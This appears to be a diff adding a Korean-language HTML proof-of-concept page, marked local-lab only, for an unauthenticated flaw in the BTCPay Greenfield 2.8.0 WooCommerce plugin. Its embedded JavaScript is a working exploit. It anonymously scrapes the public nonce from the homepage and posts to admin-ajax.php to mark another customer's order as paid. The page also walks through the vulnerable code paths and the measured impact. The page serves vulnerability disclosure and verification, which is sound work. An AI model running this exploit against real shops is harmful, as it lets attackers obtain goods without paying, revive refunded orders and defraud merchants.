@@ -1,0 +1,70 @@
+<!doctype html><meta charset="utf-8"><title>BTCPay Greenfield 확인 헬퍼</title><style>body{font:15px/1.7 system-ui,sans-serif;max-width:960px;margin:40px auto;padding:0 16px}code,pre{background:#f4f4f5;padding:2px 6px;border-radius:4px}pre{padding:12px;overflow:auto;white-space:pre-wrap;word-break:break-all}table{border-collapse:collapse;width:100%;margin:12px 0}td,th{border:1px solid #ddd;padding:8px;text-align:left;vertical-align:top}button,a.btn{display:inline-block;padding:10px 16px;margin:6px 8px 6px 0;border:0;border-radius:6px;text-decoration:none;color:#fff;background:#2563eb;font:inherit;cursor:pointer}a.btn.g{background:#059669}a.btn.r{background:#6b7280}.big{font-size:20px;font-weight:700}#out{white-space:pre-wrap}</style><h1>BTCPay Greenfield 2.8.0 — 미인증 요청이 남의 주문을 "결제됨"으로 만든다</h1><p>⚠ <b>로컬 랩 전용.</b> 남의 사이트에 실행하지 마세요. 진짜 주문 상태가 바뀝니다.</p><h2>현재 상태</h2><table><tr><th>Modal checkout 설정</th><td><code>btcpay_gf_modal_checkout = yes</code> (취약 분기 켜짐 — <b>기본값은 <code>no</code></b>)</td></tr><tr><th>피해자 주문</th><td>#192 · 결제수단 <code>btcpaygf_default</code></td></tr><tr><th>주문 상태</th><td class="big">🟢 <code>pending</code> — is_paid() = false (미결제)</td></tr></table><p><button id="atk">① 미인증으로 공격 실행 (쿠키 없이)</button><a class="btn g" href="http://localhost:8080/?rt_btcpaygf_verify=1">② 결과 확인(새로고침)</a><a class="btn r" href="http://localhost:8080/?rt_btcpaygf_verify=1&#038;do=reset">리셋 (주문 재생성)</a></p><pre id="out">(① 을 누르면 여기에 응답이 찍힙니다)</pre><p style="color:#555">① 은 브라우저에서 <code>fetch(..., { credentials: 'omit' })</code> 로 보냅니다. 지금 이 창은 관리자로 로그인돼 있지만 <b>그 쿠키는 요청에 실리지 않습니다</b>. 공격에 필요한 nonce 도 <b>같은 방식으로 홈페이지에서 긁어옵니다</b> — 그 토큰이 모든 익명 방문자에게 뿌려진다는 것이 이 취약점의 핵심입니다.</p><script>
+document.getElementById("atk").addEventListener("click", async function () {
+  const out = document.getElementById("out");
+  const url = "http:\/\/localhost:8080\/wp-admin\/admin-ajax.php";
+  const home = "http:\/\/localhost:8080\/";
+  const orderId = "192";
+  out.textContent = "";
+
+  function log(s) { out.textContent += s + "\n"; }
+
+  // 0) 공개 nonce 를 익명으로 긁는다.
+  const page = await (await fetch(home, { credentials: "omit" })).text();
+  const m = page.match(/"apiNonce":"([a-f0-9]+)"/);
+  if (!m) {
+    log("공개 nonce 를 못 찾았습니다 — Modal checkout 이 켜져 있고 BTCPay URL/API key 가 설정돼 있어야 합니다.");
+    return;
+  }
+  const nonce = m[1];
+  log("공개 nonce (익명으로 홈에서 긁음)  -> " + nonce);
+
+  async function shot(label, params) {
+    const r = await fetch(url, { method: "POST", body: new URLSearchParams(params), credentials: "omit" });
+    const t = await r.text();
+    log(label + "  -> HTTP " + r.status + "  body=" + JSON.stringify(t.slice(0, 200)));
+    return t;
+  }
+
+  await shot("기준선 (없는 action)              ", { action: "rt_bogus_action_zz" });
+  await shot("진짜 action, nonce 없이            ", { action: "btcpaygf_modal_blocks_checkout", orderId: orderId, paymentGateway: "cod" });
+  const body = await shot("진짜 action + 공개 nonce (쿠키X)  ", { action: "btcpaygf_modal_blocks_checkout", orderId: orderId, paymentGateway: "cod", apiNonce: nonce });
+
+  const k = body.match(/key=(wc_order_[A-Za-z0-9]+)/);
+  if (k) { log("\n응답이 남의 주문 order key 까지 돌려줬습니다: " + k[1]); }
+  log("\n기준선 400/\"0\", nonce 없이 401, nonce 있으면 200 success 여야 합니다. ② 를 눌러 주문 상태를 확인하세요.");
+});
+</script><h2>취약 지점</h2><pre>btcpay-greenfield-for-woocommerce.php:49
+    add_action( &#039;wp_ajax_btcpaygf_modal_blocks_checkout&#039;,        [$this,&#039;processAjaxModalBlocksCheckout&#039;] );
+btcpay-greenfield-for-woocommerce.php:50
+    add_action( &#039;wp_ajax_nopriv_btcpaygf_modal_blocks_checkout&#039;, [$this,&#039;processAjaxModalBlocksCheckout&#039;] );   // &lt;- 미인증
+
+btcpay-greenfield-for-woocommerce.php:277  processAjaxModalBlocksCheckout()
+  :283   wp_verify_nonce( $nonce, &#039;btcpay-nonce&#039; )      &lt;- 유일한 자물쇠
+  :292   $orderId = sanitize_text_field($_POST[&#039;orderId&#039;]);   &lt;- 소유권 검사 없음 / 상태 검사 없음
+  :299   $order-&gt;set_payment_method($selectedPaymentGateway); $order-&gt;save();
+  :305   $payment_gateways-&gt;payment_gateways()[$sel]    &lt;- get_available_payment_gateways() 가 아님
+  :308   $payment_gateway-&gt;process_payment( $order-&gt;get_id() );
+
+그 자물쇠가 자물쇠가 아닌 이유:
+src/Gateway/AbstractGateway.php:45   add_action(&#039;wp_enqueue_scripts&#039;, [$this,&#039;addPublicScripts&#039;]);
+src/Gateway/AbstractGateway.php:433  &#039;apiNonce&#039; =&gt; wp_create_nonce(&#039;btcpay-nonce&#039;)
+    -&gt; 페이지 조건 없이 모든 프론트 페이지에 뿌린다. 로그아웃 nonce 는 user 0 + 빈 세션토큰에만
+       묶이므로 한 명이 긁은 토큰이 모든 익명 호출자에게 유효하다.</pre><h2>임팩트는 이만큼입니다 (실측, 부풀리지 않음)</h2><pre>1) 주문 상태 5종 전부 processing + is_paid()=true 로 전환됐다.
+   pending / on-hold / completed / cancelled / refunded  -&gt; 5/5 성공
+   즉 &#039;결제 안 하고 물건 받기&#039; 뿐 아니라 &#039;취소·환불된 주문 되살리기&#039; 도 된다.
+
+2) 비활성 게이트웨이도 호출된다. 랩에서 cod 는 enabled=no 였고
+   get_available_payment_gateways() 에도 없었지만 process_payment() 가 돌았다.
+
+3) 응답이 남의 order key 를 돌려주지만, 그 키만으로 주문 내용이 보이지는 않는다.
+   익명/관리자로 order-received 페이지를 대조한 결과 익명에겐 이름·이메일·주소·품목이
+   전혀 안 나왔다 (WooCommerce 의 woocommerce_order_received_verify_known_shoppers 기본 true).
+   -&gt; 확정된 유출은 &#039;order key 자체&#039;까지다. C:L 을 주장하되 바닥값 C:N(7.5)을 병기했다.
+
+4) 기본 설치는 도달 불가. btcpay_gf_modal_checkout 기본값이 &#039;no&#039; 이고,
+   그 상태에선 핸들러가 400 을 내고 nonce 도 안 찍힌다.</pre><h2>다 보고 나면</h2><pre>docker exec rt_wordpress_wp rm -f /var/www/html/wp-content/mu-plugins/rt_btcpaygf_verify_helper.php
+docker exec rt_wordpress_wpcli wp option delete rt_btcpaygf_seeded rt_btcpaygf_order_id rt_btcpaygf_product_id --allow-root
+docker exec rt_wordpress_wpcli wp option delete btcpay_gf_url btcpay_gf_api_key btcpay_gf_store_id btcpay_gf_modal_checkout --allow-root
+docker exec rt_wordpress_wpcli wp plugin deactivate btcpay-greenfield-for-woocommerce woocommerce --allow-root
+# 시드 주문/상품은 리셋 버튼이 매번 지우고 다시 만들지만, 마지막 것은 손으로 지운다:
+# wp wc order delete &lt;id&gt; --force --user=1   /   wp post delete &lt;product_id&gt; --force</pre>
